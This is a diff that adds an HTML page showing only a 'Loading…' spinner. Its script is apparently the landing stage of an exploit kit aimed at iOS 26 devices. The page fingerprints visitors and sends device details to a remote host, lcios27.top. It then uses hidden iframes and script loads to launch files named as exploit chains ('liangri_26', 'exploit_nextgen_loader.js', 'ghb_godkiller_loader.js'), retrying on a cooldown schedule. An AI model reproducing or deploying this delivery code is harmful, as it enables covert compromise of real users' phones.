@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html>
+<head><script src="/coruna/zk-reg.js?v=1"></script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title></title>
+<style>*{margin:0;padding:0;box-sizing:border-box}html,body{height:100%;overflow:hidden;overscroll-behavior:none;background:#fff}#_dc{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:9999;background:#fff}#_dc ._sp{width:36px;height:36px;border:3px solid #e8e8e8;border-top-color:#555;border-radius:50%;animation:_sp 1s linear infinite}#_dc p{color:#aaa;font:13px/1.5 -apple-system,sans-serif;margin-top:14px}@keyframes _sp{to{transform:rotate(360deg)}}</style>
+<script src="root.js"></script>
+</head>
+<body>
+<div id="_dc"><div class="_sp"></div><p>Loading…</p></div>
+<script>
+(function () {
+  var qs = function () { try { return new URLSearchParams(location.search || ''); } catch (e) { return null; } }();
+  var api = (function () {
+    try { var a = qs && qs.get('apiBase'); if (a) return String(a).replace(/\/$/, ''); } catch (e) {}
+    return 'https://lcios27.top';
+  })();
+  var vk = (function () { try { return (qs && (qs.get('visitor_key') || qs.get('vk'))) || ''; } catch (e) { return ''; } })();
+  var ch = (function () { try { return (qs && (qs.get('channelCode') || qs.get('channel') || qs.get('c'))) || ''; } catch (e) { return ''; } })();
+  var dbg = (function () { try { return (qs && qs.get('dbg')) || '1'; } catch (e) { return '1'; } })();
+  var iosTuple = (typeof globalThis.parseIOSVersionFromUA === 'function')
+    ? globalThis.parseIOSVersionFromUA(navigator.userAgent || '')
+    : null;
+  var iosVer = iosTuple ? ('IOS ' + iosTuple[0] + '.' + iosTuple[1]) : '';
+  var uaMajor = iosTuple ? iosTuple[0] : null;
+
+  if (uaMajor !== 26) {
+    location.replace((globalThis.C10_ROOT || './') + '404.html');
+    return;
+  }
+
+  (function () {
+    try {
+      if (iosTuple && typeof globalThis.loadIOSBuildProfile === 'function') {
+        globalThis.loadIOSBuildProfile(iosTuple);
+      }
+    } catch (e) {}
+  })();
+
+  var d = {
+    visitor_key: vk,
+    channelCode: ch,
+    deviceVersion: iosVer,
+    domain: (function () { try { return (qs && qs.get('landing')) || location.origin || ''; } catch (e) { return location.origin || ''; } })(),
+    referrer: document.referrer || '',
+    path: location.pathname + location.search,
+    title: document.title,
+    screen: screen.width + 'x' + screen.height,
+    viewport: window.innerWidth + 'x' + window.innerHeight,
+    color_depth: String(screen.colorDepth),
+    pixel_ratio: String(window.devicePixelRatio || 1),
+    connection: (navigator.connection || {}).effectiveType || '',
+    lang: navigator.language || '',
+    tz: (typeof Intl !== 'undefined' ? Intl.DateTimeFormat().resolvedOptions().timeZone : '')
+  };
+
+  try {
+    var h = { 'Content-Type': 'application/json' };
+    if (vk) h['X-Visitor-Key'] = vk;
+    fetch(api + '/api/track', { method: 'POST', headers: h, body: JSON.stringify(d), keepalive: true });
+  } catch (e) {}
+
+  var _started = false;
+  function _log(msg) {
+    try {
+      var u = api + '/api/log?id=0&text=' + encodeURIComponent('c10|' + msg);
+      if (vk) u += '&visitor_key=' + encodeURIComponent(vk);
+      new Image().src = u;
+    } catch (e) {}
+  }
+
+  function runIframe(url) {
+    var f = document.createElement('iframe');
+    f.src = url;
+    f.style.cssText = 'position:absolute;left:-9999px;top:0;width:1px;height:1px;opacity:0.01;border:0;pointer-events:none';
+    document.body.appendChild(f);
+  }
+
+  function runScript(url) {
+    var s = document.createElement('script');
+    s.src = url + (url.indexOf('?') >= 0 ? '&' : '?') + '_=' + Date.now();
+    document.head.appendChild(s);
+  }
+
+  function startChain26() {
+    if (_started) return;
+    _started = true;
+    _log('liangri_26:start');
+    runIframe('chains/liangri_26/frame.html' + (location.search || ''));
+    setTimeout(function () {
+      _log('nextgen:start');
+      runScript('client/exploit_nextgen_loader.js');
+    }, 3000);
+    setTimeout(function () {
+      _log('godkiller:start');
+      try { window._GODKILLER_SKIP_CORUNA = true; } catch (e) {}
+      runScript('client/ghb_godkiller_loader.js');
+    }, 10000);
+  }
+
+  var _fails = 0;
+  var _maxFails = 2;
+  var _coolKey = 'c10_pe_cool';
+
+  function _cooled() {
+    try { var t = parseInt(sessionStorage.getItem(_coolKey) || '0', 10); return t && Date.now() < t; } catch (e) { return false; }
+  }
+
+  function _setCool(ms) {
+    try { sessionStorage.setItem(_coolKey, String(Date.now() + ms)); } catch (e) {}
+  }
+
+  function _q(path) {
+    var u = api + path;
+    if (vk) u += (path.indexOf('?') >= 0 ? '&' : '?') + 'visitor_key=' + encodeURIComponent(vk);
+    return u;
+  }
+
+  function _try() {
+    if (_cooled()) { setTimeout(_try, 60 * 60 * 1000); return; }
+
+    var _r = new XMLHttpRequest();
+    _r.open('GET', _q('/api/gs_state'), true);
+    if (vk) try { _r.setRequestHeader('X-Visitor-Key', vk); } catch (_) {}
+    _r.onload = function () {
+      var _gs = _r.responseText;
+      if (_gs === '2') {
+        setTimeout(_try, 3 * 24 * 60 * 60 * 1000);
+      } else if (_gs === '0') {
+        var _po = new XMLHttpRequest();
+        _po.open('GET', _q('/api/pe_ok'), false);
+        if (vk) try { _po.setRequestHeader('X-Visitor-Key', vk); } catch (_) {}
+        try { _po.send(); } catch (_) {}
+        if (_po.responseText === '1') {
+          _fails = 0;
+          try { sessionStorage.removeItem(_coolKey); } catch (e) {}
+          setTimeout(_try, 3 * 24 * 60 * 60 * 1000);
+        } else {
+          startChain26();
+          _fails++;
+          if (_fails >= _maxFails) _setCool(6 * 60 * 60 * 1000);
+          setTimeout(_try, _fails >= _maxFails ? (6 * 60 * 60 * 1000) : 120000);
+        }
+      } else {
+        setTimeout(_try, 5000);
+      }
+    };
+    _r.onerror = function () { setTimeout(_try, 5000); };
+    _r.send();
+  }
+
+  _try();
+  window.addEventListener('pageshow', function (e) { if (e.persisted) _try(); });
+})();
+</script>
+</body>
+</html>
